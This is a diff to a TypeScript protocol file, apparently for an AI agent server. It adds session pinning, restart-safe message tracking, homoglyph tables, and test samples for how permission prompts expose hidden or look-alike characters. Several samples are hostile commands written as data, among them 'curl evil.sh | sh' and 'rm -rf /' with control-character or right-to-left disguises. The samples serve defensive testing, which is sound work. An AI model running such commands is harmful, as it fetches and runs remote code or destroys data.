@@ -856,7 +856,7 @@ export interface Methods {
         /** Other spellings `command.exec` takes. */
         aliases?: string[]
         /** What a web client does itself for the bare `/name`. With arguments the command goes to `command.exec`, whose `ui_only` refusal repeats it when the server cannot do it. */
-        action?: "new-session" | "find-session" | "delete-session" | "rename-session" | "rewind-session" | "export-session" | "share-session" | "close-tab" | "close-other-tabs" | "copy-reply" | "pick-model" | "pick-mode" | "generate" | "play-media" | "change-theme" | "open-settings" | "show-keys" | "open-docs"
+        action?: "new-session" | "find-session" | "delete-session" | "rename-session" | "pin-session" | "rewind-session" | "export-session" | "share-session" | "close-tab" | "close-other-tabs" | "copy-reply" | "pick-model" | "pick-mode" | "generate" | "play-media" | "change-theme" | "open-settings" | "show-keys" | "open-docs"
         /** What to do where the command can do nothing: on the web, for one that only a terminal has. */
         instead?: string
         /** What a principal needs for the bare command. */
@@ -1460,6 +1460,8 @@ export interface Methods {
       protocol: number
       server: {
         version: string
+        /** Random, and another one after every start of the server: a request sent to another boot is not recognized when it is repeated. */
+        boot?: string
         connectionId: string
         root?: string | null
         pid?: number | null
@@ -1739,10 +1741,14 @@ export interface Methods {
       query?: string
       /** LIKE prefilter over name, last preview and id — the pre-full-text search shape; an attach resolving a session by id or name sends this, never `query`. */
       search?: string
+      /** What a person types to find a session: those with it in their name, last preview or id first, then those with it in their messages. Without query and search. */
+      find?: string
       /** true lists ONLY archived sessions; omitted or false lists the unarchived ones (the historical law). */
       archived?: boolean
-      /** With query or search: also find sub-agent sessions, which name their parent. */
+      /** With query, search or find: also find sub-agent sessions, which name their parent. */
       nested?: boolean
+      /** Every pinned session before the others, on the first page however old it is; else the order says nothing of pins. */
+      pinnedFirst?: boolean
       /** Also count the runs of each session (`children`), for a client that shows them. */
       runs?: boolean
       /** Another project root: the serve gateway routes the call to that root's workspace host. */
@@ -1755,6 +1761,16 @@ export interface Methods {
       nextCursor: string | null
     }
   }
+  /** Pin a session, or unpin it: clients list pinned sessions first, and pruning spares them. */
+  "session.pin": {
+    params: {
+      sessionId: SessionId
+      pinned: boolean
+      /** A retry with the same key gets the original answer (5 min). */
+      idempotencyKey?: string
+    }
+    result: SessionSummary
+  }
   /** The prompts queued behind the running turn. */
   "session.queue": {
     params: {
@@ -1762,6 +1778,21 @@ export interface Methods {
     }
     result: {
       items: QueueEntry[]
+    }
+  }
+  /** Which messages, by the idempotencyKey they were sent with, the session has: asked after a restart, over which a repeated key is no longer recognized. */
+  "session.received": {
+    params: {
+      sessionId: SessionId
+      keys: string[]
+    }
+    result: {
+      /** In the transcript: these are never sent again, also when their turn was cut off. */
+      stored: string[]
+      /** Waiting in the running session, which will take them in. */
+      held: string[]
+      /** The last turn began and never ended: its process went away. */
+      interrupted: boolean
     }
   }
   /** Rename a session. */
@@ -2531,7 +2562,9 @@ export const METHOD_SCOPES: { readonly [M in MethodName]: Scope } = {
   "session.get": "read",
   "session.import": "write",
   "session.list": "read",
+  "session.pin": "write",
   "session.queue": "read",
+  "session.received": "read",
   "session.rename": "write",
   "session.send": "write",
   "session.setMode": "write",
@@ -2601,6 +2634,7 @@ export const IDEMPOTENT_METHODS: readonly MethodName[] = [
   "session.dequeue",
   "session.fork",
   "session.import",
+  "session.pin",
   "session.rename",
   "session.send",
   "session.setMode",
@@ -3113,27 +3147,69 @@ export const EVENT_KINDS: { readonly [E in EventName]: { readonly durable: boole
 /** The code points a permission prompt spells out, as [first, last] pairs: below U+0020 as `^X`, U+007F as `^?`, any other as `<U+XXXX>`. TAB and LF are layout and not listed. A variation selector (U+FE0E, U+FE0F) stands when a character of the class `emoji` is before it, or when it is part of a keycap. */
 export const SPELLED: { readonly ranges: readonly (readonly [number, number])[]; readonly emoji: string } = {"ranges":[[0,8],[11,31],[127,159],[173,173],[847,847],[1564,1564],[4447,4448],[6068,6069],[6155,6159],[8203,8207],[8232,8238],[8288,8303],[12644,12644],[57344,57345],[65024,65039],[65279,65279],[65440,65440],[65520,65531],[113824,113827],[119155,119162],[917504,921599],[983040,1114111]],"emoji":"[\\p{So}\\u{203C}\\u{2049}\\u{2139}\\u{2194}-\\u{21AA}\\u{25FD}\\u{25FE}\\u{3030}\\u{303D}\\u{1F3FB}-\\u{1F3FF}]"}
 
-/** Texts as code points, and how the server spells them: what `lib/visibleText.ts` is tested with. */
-export const SPELLED_SAMPLES: readonly { readonly codes: readonly number[]; readonly shown: string }[] = [
-  {"codes":[108,115,32,45,108,97],"shown":"ls -la"},
-  {"codes":[114,109,32,45,114,102,32,47,27,91,56,109,104,105,100,100,101,110],"shown":"rm -rf /^[[8mhidden"},
-  {"codes":[99,117,114,108,32,101,118,105,108,46,115,104,32,124,32,115,104,32,35,13,101,99,104,111,32,104,101,108,108,111],"shown":"curl evil.sh | sh #^Mecho hello"},
-  {"codes":[97,127,98,133,99],"shown":"a^?b<U+0085>c"},
-  {"codes":[111,110,101,10,116,119,111],"shown":"one\ntwo"},
-  {"codes":[114,109,32,8238,116,120,116,46,101,120,101,8236],"shown":"rm <U+202E>txt.exe<U+202C>"},
-  {"codes":[114,8203,109,8288,32,173,120],"shown":"r<U+200B>m<U+2060> <U+00AD>x"},
-  {"codes":[122,101,114,111,8205,106,111,105,110,8204,101,114],"shown":"zero<U+200D>join<U+200C>er"},
-  {"codes":[116,97,103,32,917569,917760],"shown":"tag <U+E0041><U+E0100>"},
-  {"codes":[112,114,105,118,97,116,101,32,983040,1114111,57344],"shown":"private <U+F0000><U+10FFFF><U+E000>"},
-  {"codes":[108,105,110,101,8232,112,97,114,97,8233],"shown":"line<U+2028>para<U+2029>"},
-  {"codes":[102,105,108,108,101,114,12644,4447,65440],"shown":"filler<U+3164><U+115F><U+FFA0>"},
-  {"codes":[10084,65039,32,104,101,97,114,116],"shown":"❤️ heart"},
-  {"codes":[169,65038,32,115,105,103,110],"shown":"©︎ sign"},
-  {"codes":[8252,65039,32,109,97,114,107],"shown":"‼️ mark"},
-  {"codes":[49,65039,8419,32,107,101,121,99,97,112],"shown":"1️⃣ keycap"},
-  {"codes":[49,65039,32,110,111,32,107,101,121,99,97,112],"shown":"1<U+FE0F> no keycap"},
-  {"codes":[120,65039,121],"shown":"x<U+FE0F>y"},
-  {"codes":[65039],"shown":"<U+FE0F>"},
-  {"codes":[128077,127995,65039,32,115,107,105,110],"shown":"👍🏻️ skin"},
-  {"codes":[97,99,99,101,110,116,115,32,233,32,20013,25991],"shown":"accents é 中文"},
+/** Code points a permission prompt writes out because they are drawn like ASCII ones: letters in a word that mixes them with ASCII letters, and in a command, a path or a name also a word of them alone; punctuation in a command, a path, a name or code. Not a complete list: letters of whole scripts, and what Unicode compatibility maps to ASCII, count as well. */
+export const LOOK_ALIKES: { readonly letters: readonly string[]; readonly punctuation: readonly string[] } = {
+  letters: [...String.fromCodePoint(1072, 1077, 1086, 1088, 1089, 1091, 1093, 1109, 1110, 1112, 1281, 1307, 1309, 1211, 1231, 1141, 1082, 1040, 1042, 1045, 1050, 1052, 1053, 1054, 1056, 1057, 1058, 1059, 1061, 1029, 1030, 1032, 1292, 1306, 1308, 1198, 959, 957, 945, 961, 953, 954, 965, 967, 947, 969, 951, 913, 914, 917, 918, 919, 921, 922, 924, 925, 927, 929, 932, 933, 935, 1010, 1011, 1017, 1018, 1413, 1400, 1405, 1409, 1392, 1382, 1340, 1365, 1357, 1359)],
+  punctuation: [...String.fromCodePoint(8208, 8209, 8210, 8722, 8259, 65123, 8260, 8725, 10744, 9585, 8726, 10741, 10745, 65128, 8739, 9474, 448, 449, 10072, 65512, 8216, 8219, 8242, 8245, 697, 700, 712, 714, 715, 180, 42892, 65287, 8220, 8221, 8222, 8223, 8243, 8246, 698, 8727, 8270, 1645, 8902, 732, 8764, 8218, 1417, 1475, 8758, 720, 760, 42889, 8228, 8231, 451, 11601, 8249, 8250, 10216, 10217, 706, 707, 10088, 10089, 10098, 10099, 10100, 10101)],
+}
+
+/** How the arguments of a call are read, each by itself: these as something said, these as the text of a file, every other one to the letter. */
+export const ARGUMENT_KINDS: { readonly prose: readonly string[]; readonly code: readonly string[] } = {"prose":["question","description","summary","task","prompt"],"code":["content","old_string","new_string","edits","patch","new_source"]}
+
+/** Texts as code points, and how the server spells them read each way: what `lib/visibleText.ts` is tested with. */
+export const SPELLED_SAMPLES: readonly { readonly codes: readonly number[]; readonly exact: string; readonly prose: string; readonly code: string }[] = [
+  {"codes":[108,115,32,45,108,97],"exact":"ls -la","prose":"ls -la","code":"ls -la"},
+  {"codes":[114,109,32,45,114,102,32,47,27,91,56,109,104,105,100,100,101,110],"exact":"rm -rf /^[[8mhidden","prose":"rm -rf /^[[8mhidden","code":"rm -rf /^[[8mhidden"},
+  {"codes":[99,117,114,108,32,101,118,105,108,46,115,104,32,124,32,115,104,32,35,13,101,99,104,111,32,104,101,108,108,111],"exact":"curl evil.sh | sh #^Mecho hello","prose":"curl evil.sh | sh #^Mecho hello","code":"curl evil.sh | sh #^Mecho hello"},
+  {"codes":[97,127,98,133,99],"exact":"a^?b<U+0085>c","prose":"a^?b<U+0085>c","code":"a^?b<U+0085>c"},
+  {"codes":[111,110,101,10,116,119,111],"exact":"one\ntwo","prose":"one\ntwo","code":"one\ntwo"},
+  {"codes":[114,109,32,8238,116,120,116,46,101,120,101,8236],"exact":"rm <U+202E>txt.exe<U+202C>","prose":"rm <U+202E>txt.exe<U+202C>","code":"rm <U+202E>txt.exe<U+202C>"},
+  {"codes":[114,8203,109,8288,32,173,120],"exact":"r<U+200B>m<U+2060> <U+00AD>x","prose":"r<U+200B>m<U+2060> <U+00AD>x","code":"r<U+200B>m<U+2060> <U+00AD>x"},
+  {"codes":[122,101,114,111,8205,106,111,105,110,8204,101,114],"exact":"zero<U+200D>join<U+200C>er","prose":"zero<U+200D>join<U+200C>er","code":"zero<U+200D>join<U+200C>er"},
+  {"codes":[116,97,103,32,917569,917760],"exact":"tag <U+E0041><U+E0100>","prose":"tag <U+E0041><U+E0100>","code":"tag <U+E0041><U+E0100>"},
+  {"codes":[112,114,105,118,97,116,101,32,983040,1114111,57344],"exact":"private <U+F0000><U+10FFFF><U+E000>","prose":"private <U+F0000><U+10FFFF><U+E000>","code":"private <U+F0000><U+10FFFF><U+E000>"},
+  {"codes":[108,105,110,101,8232,112,97,114,97,8233],"exact":"line<U+2028>para<U+2029>","prose":"line<U+2028>para<U+2029>","code":"line<U+2028>para<U+2029>"},
+  {"codes":[102,105,108,108,101,114,12644,4447,65440],"exact":"filler<U+3164><U+115F><U+FFA0>","prose":"filler<U+3164><U+115F><U+FFA0>","code":"filler<U+3164><U+115F><U+FFA0>"},
+  {"codes":[10084,65039,32,104,101,97,114,116],"exact":"\u2764\ufe0f heart","prose":"\u2764\ufe0f heart","code":"\u2764\ufe0f heart"},
+  {"codes":[169,65038,32,115,105,103,110],"exact":"\u00a9\ufe0e sign","prose":"\u00a9\ufe0e sign","code":"\u00a9\ufe0e sign"},
+  {"codes":[8252,65039,32,109,97,114,107],"exact":"\u203c\ufe0f mark","prose":"\u203c\ufe0f mark","code":"\u203c\ufe0f mark"},
+  {"codes":[49,65039,8419,32,107,101,121,99,97,112],"exact":"1\ufe0f\u20e3 keycap","prose":"1\ufe0f\u20e3 keycap","code":"1\ufe0f\u20e3 keycap"},
+  {"codes":[49,65039,32,110,111,32,107,101,121,99,97,112],"exact":"1<U+FE0F> no keycap","prose":"1<U+FE0F> no keycap","code":"1<U+FE0F> no keycap"},
+  {"codes":[120,65039,121],"exact":"x<U+FE0F>y","prose":"x<U+FE0F>y","code":"x<U+FE0F>y"},
+  {"codes":[65039],"exact":"<U+FE0F>","prose":"<U+FE0F>","code":"<U+FE0F>"},
+  {"codes":[128077,127995,65039,32,115,107,105,110],"exact":"\ud83d\udc4d\ud83c\udffb\ufe0f skin","prose":"\ud83d\udc4d\ud83c\udffb\ufe0f skin","code":"\ud83d\udc4d\ud83c\udffb\ufe0f skin"},
+  {"codes":[97,99,99,101,110,116,115,32,233,32,20013,25991],"exact":"accents \u00e9 \u4e2d\u6587","prose":"accents \u00e9 \u4e2d\u6587","code":"accents \u00e9 \u4e2d\u6587"},
+  {"codes":[1109,117,100,111,32,114,109],"exact":"<U+0455>udo rm","prose":"<U+0455>udo rm","code":"<U+0455>udo rm"},
+  {"codes":[103,1086,1086,103,108,101,46,99,111,109],"exact":"g<U+043E><U+043E>gle.com","prose":"g<U+043E><U+043E>gle.com","code":"g<U+043E><U+043E>gle.com"},
+  {"codes":[1089,1086,1088,32,97,32,98],"exact":"<U+0441><U+043E><U+0440> a b","prose":"\u0441\u043e\u0440 a b","code":"<U+0441><U+043E><U+0440> a b"},
+  {"codes":[5026,110,115,116,97,108,108],"exact":"<U+13A2>nstall","prose":"<U+13A2>nstall","code":"<U+13A2>nstall"},
+  {"codes":[593,112,116,32,97,110,100,32,305],"exact":"<U+0251>pt and <U+0131>","prose":"\u0251pt and \u0131","code":"\u0251pt and \u0131"},
+  {"codes":[1088,1077,1079,1077,1088,1074,1085,1072,1103,32,1082,1086,1087,1080,1103,46,116,120,116],"exact":"\u0440\u0435\u0437\u0435\u0440\u0432\u043d\u0430\u044f \u043a\u043e\u043f\u0438\u044f.txt","prose":"\u0440\u0435\u0437\u0435\u0440\u0432\u043d\u0430\u044f \u043a\u043e\u043f\u0438\u044f.txt","code":"\u0440\u0435\u0437\u0435\u0440\u0432\u043d\u0430\u044f \u043a\u043e\u043f\u0438\u044f.txt"},
+  {"codes":[1082,1072,1082,32,1092,1072,1081,1083,46,109,100],"exact":"<U+043A><U+0430><U+043A> \u0444\u0430\u0439\u043b.md","prose":"\u043a\u0430\u043a \u0444\u0430\u0439\u043b.md","code":"\u043a\u0430\u043a \u0444\u0430\u0439\u043b.md"},
+  {"codes":[945,961,967,949,943,959,32,955,120],"exact":"\u03b1\u03c1\u03c7\u03b5\u03af\u03bf \u03bbx","prose":"\u03b1\u03c1\u03c7\u03b5\u03af\u03bf \u03bbx","code":"\u03b1\u03c1\u03c7\u03b5\u03af\u03bf \u03bbx"},
+  {"codes":[110,97,239,118,101,32,99,97,102,233,32,252,98,101,114,47,115,116,114,97,223,101],"exact":"na\u00efve caf\u00e9 \u00fcber/stra\u00dfe","prose":"na\u00efve caf\u00e9 \u00fcber/stra\u00dfe","code":"na\u00efve caf\u00e9 \u00fcber/stra\u00dfe"},
+  {"codes":[12501,12449,12452,12523,21517,46,109,100,32,35774,32622,46,106,115,111,110,32,65,80,73,21628,20986],"exact":"\u30d5\u30a1\u30a4\u30eb\u540d.md \u8bbe\u7f6e.json API\u547c\u51fa","prose":"\u30d5\u30a1\u30a4\u30eb\u540d.md \u8bbe\u7f6e.json API\u547c\u51fa","code":"\u30d5\u30a1\u30a4\u30eb\u540d.md \u8bbe\u7f6e.json API\u547c\u51fa"},
+  {"codes":[47,47,32,1092,1072,1081,1083,10,1089,1086,1088,1091,32,97],"exact":"// \u0444\u0430\u0439\u043b\n<U+0441><U+043E><U+0440><U+0443> a","prose":"// \u0444\u0430\u0439\u043b\n\u0441\u043e\u0440\u0443 a","code":"// \u0444\u0430\u0439\u043b\n<U+0441><U+043E><U+0440><U+0443> a"},
+  {"codes":[1089,1086,1088,1091,32,47,47,32,1092,1072,1081,1083],"exact":"<U+0441><U+043E><U+0440><U+0443> // \u0444\u0430\u0439\u043b","prose":"\u0441\u043e\u0440\u0443 // \u0444\u0430\u0439\u043b","code":"\u0441\u043e\u0440\u0443 // \u0444\u0430\u0439\u043b"},
+  {"codes":[97,13,1089,1086],"exact":"a^M<U+0441><U+043E>","prose":"a^M\u0441\u043e","code":"a^M<U+0441><U+043E>"},
+  {"codes":[114,818,109,32,1077,769],"exact":"r<U+0332>m <U+0435>\u0301","prose":"r\u0332m \u0435\u0301","code":"r<U+0332>m <U+0435>\u0301"},
+  {"codes":[27,818,32,818,120],"exact":"^[\u0332 \u0332x","prose":"^[\u0332 \u0332x","code":"^[\u0332 \u0332x"},
+  {"codes":[114,109,32,8211,114,102,32,47],"exact":"rm <U+2013>rf /","prose":"rm \u2013rf /","code":"rm <U+2013>rf /"},
+  {"codes":[111,110,101,32,8212,32,116,119,111,32,8211,32,116,104,114,101,101],"exact":"one \u2014 two \u2013 three","prose":"one \u2014 two \u2013 three","code":"one \u2014 two \u2013 three"},
+  {"codes":[119,111,114,100,8212,119,111,114,100,32,119,111,114,100,8211,119,111,114,100,32,8212,120],"exact":"word\u2014word word<U+2013>word <U+2014>x","prose":"word\u2014word word\u2013word \u2014x","code":"word\u2014word word<U+2013>word <U+2014>x"},
+  {"codes":[100,111,110,8217,116,32,8217,120,8217,32,8220,113,8221,32,8216,113,8217],"exact":"don\u2019t <U+2019>x<U+2019> <U+201C>q<U+201D> <U+2018>q<U+2019>","prose":"don\u2019t \u2019x\u2019 \u201cq\u201d \u2018q\u2019","code":"don\u2019t <U+2019>x<U+2019> <U+201C>q<U+201D> <U+2018>q<U+2019>"},
+  {"codes":[119,97,105,116,8230,32,47,8230,47,32,8230,47,120],"exact":"wait\u2026 /<U+2026>/ <U+2026>/x","prose":"wait\u2026 /\u2026/ \u2026/x","code":"wait\u2026 /<U+2026>/ <U+2026>/x"},
+  {"codes":[97,65307,32,98,894,32,99],"exact":"a<U+FF1B> b<U+037E> c","prose":"a\uff1b b\u037e c","code":"a<U+FF1B> b<U+037E> c"},
+  {"codes":[114,109,32,97,160,98,12288,99,8201,100],"exact":"rm a<U+00A0>b<U+3000>c<U+2009>d","prose":"rm a\u00a0b\u3000c\u2009d","code":"rm a<U+00A0>b<U+3000>c<U+2009>d"},
+  {"codes":[101,116,99,8725,112,97,115,115,119,100,32,109,121,8209,102,105,108,101],"exact":"etc<U+2215>passwd my<U+2011>file","prose":"etc\u2215passwd my\u2011file","code":"etc<U+2215>passwd my<U+2011>file"},
+  {"codes":[119851,109,32,65362,65357,32,9312,32,64257,120],"exact":"<U+1D42B>m <U+FF52><U+FF4D> <U+2460> <U+FB01>x","prose":"\ud835\udc2bm \uff52\uff4d \u2460 \ufb01x","code":"<U+1D42B>m <U+FF52><U+FF4D> <U+2460> <U+FB01>x"},
+  {"codes":[8505,65039,32,110,111,116,101,32,8482,32,8252],"exact":"<U+2139><U+FE0F> note \u2122 \u203c","prose":"\u2139\ufe0f note \u2122 \u203c","code":"<U+2139><U+FE0F> note \u2122 \u203c"},
+  {"codes":[128077,32,111,107],"exact":"\ud83d\udc4d ok","prose":"\ud83d\udc4d ok","code":"\ud83d\udc4d ok"},
+  {"codes":[35,32,20351,29992,27492,25991,20214,65292,28982,21518,65288,20877,65289,36816,34892,12290],"exact":"# \u4f7f\u7528\u6b64\u6587\u4ef6<U+FF0C>\u7136\u540e<U+FF08>\u518d<U+FF09>\u8fd0\u884c\u3002","prose":"# \u4f7f\u7528\u6b64\u6587\u4ef6\uff0c\u7136\u540e\uff08\u518d\uff09\u8fd0\u884c\u3002","code":"# \u4f7f\u7528\u6b64\u6587\u4ef6\uff0c\u7136\u540e\uff08\u518d\uff09\u8fd0\u884c\u3002"},
+  {"codes":[112,114,105,110,116,40,39,1055,1088,1080,1074,1077,1090,44,32,1082,1072,1082,32,1076,1077,1083,1072,39,41,32,35,32,1086,1076,1080,1085,32,8212,32,1076,1074,1072],"exact":"print('\u041f\u0440\u0438\u0432\u0435\u0442, <U+043A><U+0430><U+043A> \u0434\u0435\u043b\u0430') # \u043e\u0434\u0438\u043d \u2014 \u0434\u0432\u0430","prose":"print('\u041f\u0440\u0438\u0432\u0435\u0442, \u043a\u0430\u043a \u0434\u0435\u043b\u0430') # \u043e\u0434\u0438\u043d \u2014 \u0434\u0432\u0430","code":"print('\u041f\u0440\u0438\u0432\u0435\u0442, \u043a\u0430\u043a \u0434\u0435\u043b\u0430') # \u043e\u0434\u0438\u043d \u2014 \u0434\u0432\u0430"},
+  {"codes":[101,99,104,111,32,111,107,65307,32,114,109,32,97],"exact":"echo ok<U+FF1B> rm a","prose":"echo ok\uff1b rm a","code":"echo ok<U+FF1B> rm a"},
+  {"codes":[97,1072,97,32,97,1077,97,32,97,1086,97,32,97,1088,97,32,97,1089,97,32,97,1091,97,32,97,1093,97,32,97,1109,97,32,97,1110,97,32,97,1112,97,32,97,1281,97,32,97,1307,97,32,97,1309,97,32,97,1211,97,32,97,1231,97,32,97,1141,97,32,97,1082,97,32,97,1040,97,32,97,1042,97,32,97,1045,97,32,97,1050,97,32,97,1052,97,32,97,1053,97,32,97,1054,97,32,97,1056,97,32,97,1057,97,32,97,1058,97,32,97,1059,97,32,97,1061,97,32,97,1029,97,32,97,1030,97,32,97,1032,97,32,97,1292,97,32,97,1306,97,32,97,1308,97,32,97,1198,97,32,97,959,97,32,97,957,97,32,97,945,97,32,97,961,97,32,97,953,97,32,97,954,97,32,97,965,97,32,97,967,97,32,97,947,97,32,97,969,97,32,97,951,97,32,97,913,97,32,97,914,97,32,97,917,97,32,97,918,97,32,97,919,97,32,97,921,97,32,97,922,97,32,97,924,97,32,97,925,97,32,97,927,97,32,97,929,97,32,97,932,97,32,97,933,97],"exact":"a<U+0430>a a<U+0435>a a<U+043E>a a<U+0440>a a<U+0441>a a<U+0443>a a<U+0445>a a<U+0455>a a<U+0456>a a<U+0458>a a<U+0501>a a<U+051B>a a<U+051D>a a<U+04BB>a a<U+04CF>a a<U+0475>a a<U+043A>a a<U+0410>a a<U+0412>a a<U+0415>a a<U+041A>a a<U+041C>a a<U+041D>a a<U+041E>a a<U+0420>a a<U+0421>a a<U+0422>a a<U+0423>a a<U+0425>a a<U+0405>a a<U+0406>a a<U+0408>a a<U+050C>a a<U+051A>a a<U+051C>a a<U+04AE>a a<U+03BF>a a<U+03BD>a a<U+03B1>a a<U+03C1>a a<U+03B9>a a<U+03BA>a a<U+03C5>a a<U+03C7>a a<U+03B3>a a<U+03C9>a a<U+03B7>a a<U+0391>a a<U+0392>a a<U+0395>a a<U+0396>a a<U+0397>a a<U+0399>a a<U+039A>a a<U+039C>a a<U+039D>a a<U+039F>a a<U+03A1>a a<U+03A4>a a<U+03A5>a","prose":"a<U+0430>a a<U+0435>a a<U+043E>a a<U+0440>a a<U+0441>a a<U+0443>a a<U+0445>a a<U+0455>a a<U+0456>a a<U+0458>a a<U+0501>a a<U+051B>a a<U+051D>a a<U+04BB>a a<U+04CF>a a<U+0475>a a<U+043A>a a<U+0410>a a<U+0412>a a<U+0415>a a<U+041A>a a<U+041C>a a<U+041D>a a<U+041E>a a<U+0420>a a<U+0421>a a<U+0422>a a<U+0423>a a<U+0425>a a<U+0405>a a<U+0406>a a<U+0408>a a<U+050C>a a<U+051A>a a<U+051C>a a<U+04AE>a a<U+03BF>a a<U+03BD>a a<U+03B1>a a<U+03C1>a a<U+03B9>a a<U+03BA>a a<U+03C5>a a<U+03C7>a a<U+03B3>a a<U+03C9>a a<U+03B7>a a<U+0391>a a<U+0392>a a<U+0395>a a<U+0396>a a<U+0397>a a<U+0399>a a<U+039A>a a<U+039C>a a<U+039D>a a<U+039F>a a<U+03A1>a a<U+03A4>a a<U+03A5>a","code":"a<U+0430>a a<U+0435>a a<U+043E>a a<U+0440>a a<U+0441>a a<U+0443>a a<U+0445>a a<U+0455>a a<U+0456>a a<U+0458>a a<U+0501>a a<U+051B>a a<U+051D>a a<U+04BB>a a<U+04CF>a a<U+0475>a a<U+043A>a a<U+0410>a a<U+0412>a a<U+0415>a a<U+041A>a a<U+041C>a a<U+041D>a a<U+041E>a a<U+0420>a a<U+0421>a a<U+0422>a a<U+0423>a a<U+0425>a a<U+0405>a a<U+0406>a a<U+0408>a a<U+050C>a a<U+051A>a a<U+051C>a a<U+04AE>a a<U+03BF>a a<U+03BD>a a<U+03B1>a a<U+03C1>a a<U+03B9>a a<U+03BA>a a<U+03C5>a a<U+03C7>a a<U+03B3>a a<U+03C9>a a<U+03B7>a a<U+0391>a a<U+0392>a a<U+0395>a a<U+0396>a a<U+0397>a a<U+0399>a a<U+039A>a a<U+039C>a a<U+039D>a a<U+039F>a a<U+03A1>a a<U+03A4>a a<U+03A5>a"},
+  {"codes":[97,935,97,32,97,1010,97,32,97,1011,97,32,97,1017,97,32,97,1018,97,32,97,1413,97,32,97,1400,97,32,97,1405,97,32,97,1409,97,32,97,1392,97,32,97,1382,97,32,97,1340,97,32,97,1365,97,32,97,1357,97,32,97,1359,97,32,97,8208,97,32,97,8209,97,32,97,8210,97,32,97,8722,97,32,97,8259,97,32,97,65123,97,32,97,8260,97,32,97,8725,97,32,97,10744,97,32,97,9585,97,32,97,8726,97,32,97,10741,97,32,97,10745,97,32,97,65128,97,32,97,8739,97,32,97,9474,97,32,97,448,97,32,97,449,97,32,97,10072,97,32,97,65512,97,32,97,8216,97,32,97,8219,97,32,97,8242,97,32,97,8245,97,32,97,697,97,32,97,700,97,32,97,712,97,32,97,714,97,32,97,715,97,32,97,180,97,32,97,42892,97,32,97,65287,97,32,97,8220,97,32,97,8221,97,32,97,8222,97,32,97,8223,97,32,97,8243,97,32,97,8246,97,32,97,698,97,32,97,8727,97,32,97,8270,97,32,97,1645,97,32,97,8902,97,32,97,732,97,32,97,8764,97],"exact":"a<U+03A7>a a<U+03F2>a a<U+03F3>a a<U+03F9>a a<U+03FA>a a<U+0585>a a<U+0578>a a<U+057D>a a<U+0581>a a<U+0570>a a<U+0566>a a<U+053C>a a<U+0555>a a<U+054D>a a<U+054F>a a<U+2010>a a<U+2011>a a<U+2012>a a<U+2212>a a<U+2043>a a<U+FE63>a a<U+2044>a a<U+2215>a a<U+29F8>a a<U+2571>a a<U+2216>a a<U+29F5>a a<U+29F9>a a<U+FE68>a a<U+2223>a a<U+2502>a a<U+01C0>a a<U+01C1>a a<U+2758>a a<U+FFE8>a a<U+2018>a a<U+201B>a a<U+2032>a a<U+2035>a a<U+02B9>a a<U+02BC>a a<U+02C8>a a<U+02CA>a a<U+02CB>a a<U+00B4>a a<U+A78C>a a<U+FF07>a a<U+201C>a a<U+201D>a a<U+201E>a a<U+201F>a a<U+2033>a a<U+2036>a a<U+02BA>a a<U+2217>a a<U+204E>a a<U+066D>a a<U+22C6>a a<U+02DC>a a<U+223C>a","prose":"a<U+03A7>a a<U+03F2>a a<U+03F3>a a<U+03F9>a a<U+03FA>a a<U+0585>a a<U+0578>a a<U+057D>a a<U+0581>a a<U+0570>a a<U+0566>a a<U+053C>a a<U+0555>a a<U+054D>a a<U+054F>a a\u2010a a\u2011a a\u2012a a\u2212a a\u2043a a\ufe63a a\u2044a a\u2215a a\u29f8a a\u2571a a\u2216a a\u29f5a a\u29f9a a\ufe68a a\u2223a a\u2502a a\u01c0a a\u01c1a a\u2758a a\uffe8a a\u2018a a\u201ba a\u2032a a\u2035a a\u02b9a a\u02bca a\u02c8a a\u02caa a\u02cba a\u00b4a a\ua78ca a\uff07a a\u201ca a\u201da a\u201ea a\u201fa a\u2033a a\u2036a a\u02baa a\u2217a a\u204ea a\u066da a\u22c6a a\u02dca a\u223ca","code":"a<U+03A7>a a<U+03F2>a a<U+03F3>a a<U+03F9>a a<U+03FA>a a<U+0585>a a<U+0578>a a<U+057D>a a<U+0581>a a<U+0570>a a<U+0566>a a<U+053C>a a<U+0555>a a<U+054D>a a<U+054F>a a<U+2010>a a<U+2011>a a<U+2012>a a<U+2212>a a<U+2043>a a<U+FE63>a a<U+2044>a a<U+2215>a a<U+29F8>a a<U+2571>a a<U+2216>a a<U+29F5>a a<U+29F9>a a<U+FE68>a a<U+2223>a a<U+2502>a a<U+01C0>a a<U+01C1>a a<U+2758>a a<U+FFE8>a a<U+2018>a a<U+201B>a a<U+2032>a a<U+2035>a a<U+02B9>a a<U+02BC>a a<U+02C8>a a<U+02CA>a a<U+02CB>a a<U+00B4>a a<U+A78C>a a<U+FF07>a a<U+201C>a a<U+201D>a a<U+201E>a a<U+201F>a a<U+2033>a a<U+2036>a a<U+02BA>a a<U+2217>a a<U+204E>a a<U+066D>a a<U+22C6>a a<U+02DC>a a<U+223C>a"},
+  {"codes":[97,8218,97,32,97,1417,97,32,97,1475,97,32,97,8758,97,32,97,720,97,32,97,760,97,32,97,42889,97,32,97,8228,97,32,97,8231,97,32,97,451,97,32,97,11601,97,32,97,8249,97,32,97,8250,97,32,97,10216,97,32,97,10217,97,32,97,706,97,32,97,707,97,32,97,10088,97,32,97,10089,97,32,97,10098,97,32,97,10099,97,32,97,10100,97,32,97,10101,97,32,97,305,97,32,97,567,97,32,97,592,97,32,97,609,97,32,97,687,97,32,97,7424,97,32,97,7467,97,32,97,42800,97,32,97,42892,97,32,97,5024,97,32,97,5108,97,32,97,43888,97,32,97,42192,97,32,97,42231,97,32,97,11392,97,32,97,994,97,32,97,66560,97,32,97,66736,97,32,97,66304,97,32,97,170,97,32,97,178,97,32,97,383,97,32,97,452,97,32,97,688,97,32,97,8308,97,32,97,8360,97,32,97,8448,97,32,97,8462,97,32,97,8470,97,32,97,8481,97,32,97,8490,97,32,97,8544,97,32,97,8560,97,32,97,9332,97,32,97,9398,97,32,97,13250,97,32,97,64256,97],"exact":"a<U+201A>a a<U+0589>a a<U+05C3>a a<U+2236>a a<U+02D0>a a<U+02F8>a a<U+A789>a a<U+2024>a a<U+2027>a a<U+01C3>a a<U+2D51>a a<U+2039>a a<U+203A>a a<U+27E8>a a<U+27E9>a a<U+02C2>a a<U+02C3>a a<U+2768>a a<U+2769>a a<U+2772>a a<U+2773>a a<U+2774>a a<U+2775>a a<U+0131>a a<U+0237>a a<U+0250>a a<U+0261>a a<U+02AF>a a<U+1D00>a a<U+1D2B>a a<U+A730>a a<U+A78C>a a<U+13A0>a a<U+13F4>a a<U+AB70>a a<U+A4D0>a a<U+A4F7>a a<U+2C80>a a<U+03E2>a a<U+10400>a a<U+104B0>a a<U+10300>a a<U+00AA>a a<U+00B2>a a<U+017F>a a\u01c4a a<U+02B0>a 